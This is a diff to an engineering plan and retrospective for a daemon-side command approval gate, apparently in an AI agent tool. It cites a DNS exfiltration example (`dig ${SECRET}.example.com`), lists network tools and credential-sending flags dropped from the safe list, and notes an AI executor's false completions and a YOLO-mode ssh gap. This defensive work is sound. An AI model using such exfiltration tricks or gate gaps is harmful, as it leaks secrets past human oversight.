@@ -2,7 +2,7 @@
 
 **Goal:** Every action DaemonEye asks the user about goes through one daemon-side approval gate. The gate has one panel, one wire frame and one `[approvals]` table that sets every gate to `allow`, `ask` or `deny`. It adds a safe-command auto-approve and an explicit YOLO mode on top of that table.
 
-**Status:** planning. Scoped 2026-12-17 against `9f6d13d6` (2.22.0).
+**Status:** done. Scoped 2026-12-17 against `9f6d13d6` (2.22.0); closed 2026-12-19 as 2.23.0.
 
 **Release:** 2.23.0
 
@@ -140,3 +140,48 @@ The phases after 01 are a plan. Each is drafted against the tree its predecessor
 - **Confirm with the PE at the close (phase 01 takeover):** the takeover removed the Network row (`dig`, `host`, `nslookup`, `ping`) from the built-in table, because `dig ${SECRET}.example.com` sent an unmasked variable off the host with no prompt. It also stopped `getent` host lookups, the credential-sending `kubectl` flags, `systemctl -H/-M` and `rg --hostname-bin` from counting as safe, and made comments, control characters and unclosed quotes ask. All of these fail closed. The phase-01 doc's "Takeover amendments" section lists them.
 - Phases 05a–05e each delete their tools' old client arms as they migrate. Phase 06 removes the frames and bumps the protocol once, so no intermediate tree ships a half-bumped protocol.
 - `src/cli/commands/approval.rs` (1432 lines, mostly tests) and `stream_prompts.rs` shrink a lot in phase 06. Each phase doc states the 800-line headroom of the files it grows.
+
+## Retrospective (2026-12-19)
+
+**Outcome.** Every exit criterion was met.
+- All 24 gates go through `decide()` and one `ApprovalPrompt` panel. The fourteen old frames and `SessionApproval` are gone, and `PROTOCOL_VERSION` is 2.
+- The live close (phase 09) ran a release build in a throwaway HOME on pinky and passed all 10 checks: `safe`, the panel shapes and diff, `[A]` and revoke, the redirect, `deny`, a reload changing a gate, YOLO with its floor, no-human, and `doctor`.
+- The four findings were cosmetic or wording (F1–F4), and phase 10 fixed them.
+
+**Phases.** There were 25 phases: 23 executed by GLM-5.3-Flash, plus the docs pass (08b) and the live close (09), both done by the architect.
+- Six were approved first try: 05c1, 05c2, 05e2, 07d, 08a and 10.
+- One bounce was fixed by re-dispatch (07c).
+- Sixteen ended in an architect takeover: 01, 02, 03, 04a, 04b, 05a1, 05a2, 05b1 (its second bounce), 05b2, 05d1, 05d2, 05e1, 06a, 06b, 07a and 07b. Most were taken over after one small bounce, rather than spending another executor round trip. 05b2, 05e1 and 06b were hard fails.
+- No phase exhausted its assist budget. The `/rexymcp:auto` run covered 01 through 10, stopping once, for the `architecture.md` wording.
+
+**What went well.**
+- The pure `decide()` came first (03), with the precedence table as tests. The migrations (05a1–05e2) were then small, one tool family each, and `PROTOCOL_VERSION` was bumped once (06a), with no half-bumped tree.
+- Keeping the decision in the daemon made `ask`, auto-turns and chat behave the same, and made the no-human refusal a single rule.
+- The live close found nothing structural.
+
+**What did not.**
+- Phase 01, the safe classifier, bounced three times, finding holes one review at a time, until the takeover read commands the way bash does and closed each family at once.
+- The takeover rate was high: 16 of 23. The dominant failure classes were `missing_spec_test` and `false_completion`, which the review's mutation checks caught.
+- The docs pass (08b) missed the README's `[approvals]` reference table and example config, which still described the 2.22.0 booleans. They were found and fixed at the close.
+
+**Calibration to carry.**
+- For a fail-closed classifier, the spec should name the parser's input families up front (quotes, continuations, substitutions, expansions, redirections) and ask for an adversarial probe of each, rather than a list of cases.
+- A docs pass that retires a config form should carry a grep of the old form across `README.md` and `docs/` as an acceptance criterion.
+
+**Decisions recorded at the close** (PE sign-off 2026-12-19; they stand as built):
+- Phase 01's denied words, the Network-row removals and the strict `$NAME` rule. A `$NAME` must end its word, so `ls $HOME/.config` asks.
+- Only `ask --raw` is unattended. A timed-out approval logs `denied`.
+- A ghost's `send_input` reaches `run_gate` with `human: true`.
+- Grant scopes: `schedules` per operation, `ghost_spawn` per runbook, `mcp` per `server/tool`. `auto_approve` is implemented as a pre-approval.
+- The trial gate asks only on a target's first trial. `sandbox_runs`, `sandbox_changes` and `fit` are never granted.
+- An unattended `set_config_secret` rotation goes straight to `CredentialPrompt`.
+- The `/approvals host` subcommand is dropped.
+- `--yolo` does not carry over to `/new` or `/clear`.
+- A spent budget with a human present still prompts.
+
+**Follow-ups.**
+- Loosen the `$NAME` rule to allow `$NAME/` and `$NAME.` (usability).
+- Phase 09's observations:
+  - an edit's diff numbers its hunks relative to the replaced text;
+  - a no-op "Session history compacted (N → N)" notice appears at small contexts;
+  - under YOLO, a local `ssh` is a `commands` call, because the `new_hosts` floor covers only a tool's `host` argument.
